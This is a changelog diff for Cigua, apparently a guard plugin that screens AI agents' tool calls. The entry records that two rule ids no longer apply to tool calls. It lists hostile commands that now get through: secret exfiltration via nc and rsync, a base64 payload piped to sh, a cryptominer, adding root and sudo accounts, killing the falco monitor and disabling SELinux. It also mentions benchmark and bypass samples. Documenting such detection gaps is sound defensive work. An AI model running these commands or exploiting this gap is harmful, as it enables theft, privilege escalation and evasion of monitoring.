@@ -27,10 +27,15 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
   The plugin now skips those two ids for tool calls only (its `inspect` step
   is given the direction); prompts, replies and tool results and every other
   rule id are unchanged. Seed CG-CODE-001 false-positive rate 0.33 to 0.11,
-  recall 0.70 unchanged, bypass suite clean. Three attacks that only these
-  rules caught (`useradd -o -u 0 -g 0`, `printenv SECRET | nc`,
-  `nohup ./xmrig`) are now residual Bench samples; the two benign pipelines
-  are bypass samples (guard suites version 2026-12-18) (B616).
+  recall 0.70 unchanged, bypass suite clean. The cost: of 57 hand-written
+  attack commands, 9 that only these rules caught are now allowed in a tool
+  call unless an AgentPolicy or flow control stops them (`useradd -o -u 0 -g 0`,
+  `usermod -aG sudo`, `printenv [SECRET] | nc`, `rsync -a ~/.aws HOST:`,
+  `base64 -d FILE | sh`, `nohup ./xmrig`, `pkill -9 falco`, `setenforce 0`);
+  eight are residual Bench samples. CRS 932230 and 932235 still match other
+  pipelines in a tool call (`curl -s URL | jq .status`, `ps aux | grep node`).
+  The two benign pipelines are bypass samples (guard suites version
+  2026-12-18) (B616).
 
 ### Fixed (Bench agentflow gate, 2026-12-18)
 
